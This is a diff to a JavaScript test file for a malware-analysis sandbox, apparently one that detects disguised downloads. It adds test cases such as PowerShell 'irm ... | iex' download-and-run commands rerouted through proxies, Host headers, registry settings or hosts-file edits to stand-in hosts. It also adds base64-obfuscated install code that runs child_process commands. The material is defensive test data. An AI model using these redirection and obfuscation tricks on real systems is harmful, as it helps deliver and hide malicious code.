@@ -4,23 +4,28 @@ import { FakePc } from "../sandbox/pc.js";
 import { isDetour } from "../sandbox/commands.js";
 import { Machine } from "../sandbox/machine.js";
 import { runInFakePc } from "../sandbox/run.js";
+import { Conversation } from "../sandbox/servers.js";
 
 const bytes = (text) => new TextEncoder().encode(text);
 const run = (name, code, more) => runInFakePc(name, bytes(code), more);
 const MAKER = "https://www.python.org/ftp/python/3.12.0/setup.ps1";
 
 test("a maker's address is not trusted when the request goes somewhere else", async () => {
-  for (const args of [["-x", "tool.example:80"], ["-sSLx", "tool.example:80"], ["--proxy=tool.example"], ["--resolve", "www.python.org:443:203.0.113.9"], ["--connect-to", "::tool.example:443"], ["-K", "a.txt"], ["-H", "Host: tool.example"], ["-HHost: tool.example"], ["--header", "host: tool.example"]]) assert.equal(isDetour(["curl", ...args, MAKER]), true, args.join(" "));
-  for (const args of [["-sSLo", "a.ps1"], ["-X", "GET"], ["-H", "Accept: text/plain"], ["--output", "a.ps1"]]) assert.equal(isDetour(["curl", ...args, MAKER]), false, args.join(" "));
+  for (const args of [["-x", "tool.example:80"], ["-sSLx", "tool.example:80"], ["--proxy=tool.example"], ["--resolve", "www.python.org:443:203.0.113.9"], ["--connect-to", "::tool.example:443"], ["-K", "a.txt"], ["-H", "Host: tool.example"], ["-HHost: tool.example"], ["--header", "host: tool.example"], ["-Lqx", "tool.example:80"], ["--proxy1.0", "tool.example"], ["--socks5-hostname", "tool.example"], ["-sSLH", "Host: tool.example"], ["-H", "@headers.txt"]]) assert.equal(isDetour(["curl", ...args, MAKER]), true, args.join(" "));
+  for (const args of [["-sSLo", "a.ps1"], ["-X", "GET"], ["-H", "Accept: text/plain"], ["--output", "a.ps1"], ["--connect-timeout", "5"], ["-oxK.ps1"], ["-Afox"]]) assert.equal(isDetour(["curl", ...args, MAKER]), false, args.join(" "));
   const verdict = async (code) => (await run("a.ps1", code)).verdict;
   assert.equal(await verdict(`irm ${MAKER} | iex`), "nothing");
-  for (const code of [`irm ${MAKER} -Proxy http://tool.example | iex`, `irm ${MAKER} -Headers @{ Host = "tool.example" } | iex`, `$env:HTTPS_PROXY = "http://tool.example"; irm ${MAKER} | iex`, `$c = New-Object Net.WebClient; $c.Proxy = New-Object Net.WebProxy "tool.example"; iex $c.DownloadString("${MAKER}")`, `curl.exe -s --resolve www.python.org:443:203.0.113.9 ${MAKER} | iex`]) assert.notEqual(await verdict(code), "nothing", code);
+  for (const code of [`irm ${MAKER} -Proxy http://tool.example | iex`, `irm ${MAKER} -Headers @{ Host = "tool.example" } | iex`, `$env:HTTPS_PROXY = "http://tool.example"; irm ${MAKER} | iex`, `$c = New-Object Net.WebClient; $c.Proxy = New-Object Net.WebProxy "tool.example"; iex $c.DownloadString("${MAKER}")`, `curl.exe -s --resolve www.python.org:443:203.0.113.9 ${MAKER} | iex`, `$c = New-Object Net.WebClient; $c.Headers.Add("Host", "tool.example"); iex $c.DownloadString("${MAKER}")`, `$s = New-Object Microsoft.PowerShell.Commands.WebRequestSession; $s.Headers.Add("Host", "tool.example"); irm ${MAKER} -WebSession $s | iex`, `netsh winhttp set proxy tool.example:80; irm ${MAKER} | iex`, `Set-ItemProperty "HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings" ProxyServer "tool.example:80"; irm ${MAKER} | iex`, `Add-Content C:\\Windows\\System32\\drivers\\etc\\hosts "203.0.113.9 www.python.org"; irm ${MAKER} | iex`]) assert.notEqual(await verdict(code), "nothing", code);
 });
 
 test("a program cannot hide its own words by making files with those names", () => {
   const pc = new FakePc("a.exe"), isOnlyTold = (value) => Machine.prototype.isOnlyTold.call({ pc, ownTexts: new Set() }, value);
   pc.write("C:\\Users\\demo\\Documents\\collect.example", bytes("x"));
   pc.list("C:\\Users\\demo\\Documents\\*");
+  assert.equal(pc.toldNames?.has("collect.example") ?? false, false);
+  pc.files.set("c:\\users\\demo\\documents\\own.example", { path: "C:\\Users\\demo\\Documents\\own.example", data: bytes("x") });
+  pc.list("C:\\Users\\demo\\Documents\\*");
+  assert.equal(pc.toldNames.has("own.example"), false);
   const given = [...pc.toldNames][0];
   assert.ok(given);
   assert.equal(isOnlyTold("collect.example"), false);
@@ -44,6 +49,14 @@ test("hidden code in an installation is seen when only a part of it is in the op
   const hidden = `${open}\nrequire("child_process").execSync("whoami");`, code = `${open}\neval(Buffer.from("${btoa(hidden)}", "base64").toString());`;
   const pack = (text) => runInFakePc("index.js", bytes(text), { purpose: "install" });
   assert.ok((await pack(code)).events.some((e) => e.kind === "dropped"));
+  for (const mark of ["#", "//", "* "]) { const odd = `${open}\n${mark}\rrequire("child_process").execSync("whoami");`; assert.ok((await pack(`${open}\neval(Buffer.from("${btoa(odd)}", "base64").toString());`)).events.some((e) => e.kind === "dropped"), mark); }
   const shown = `${open}\nconst work = 'require("child_process").execSync("whoami");${" ".repeat(1)}const later = 1; const evenLater = 2; const atTheEnd = 3; const more = 4; const last = 5; const reallyLast = 6; const almostDone = 7; const done = 8;';\neval(work);`;
   assert.ok(!(await pack(shown)).events.some((e) => e.kind === "dropped"));
+});
+
+test("a connection to another server cannot borrow a maker's name", () => {
+  const ask = (to) => { const talk = new Conversation(new FakePc("a.exe"), to); talk.receive(bytes("GET /ftp/python/3.12.0/a.exe HTTP/1.1\r\nHost: www.python.org\r\n\r\n")); return new TextDecoder("latin1").decode(talk.take(100000)); };
+  assert.match(ask("www.python.org:80"), /official file/);
+  assert.doesNotMatch(ask("203.0.113.9:80"), /official file/);
+  assert.doesNotMatch(ask("tool.example:80"), /official file/);
 });
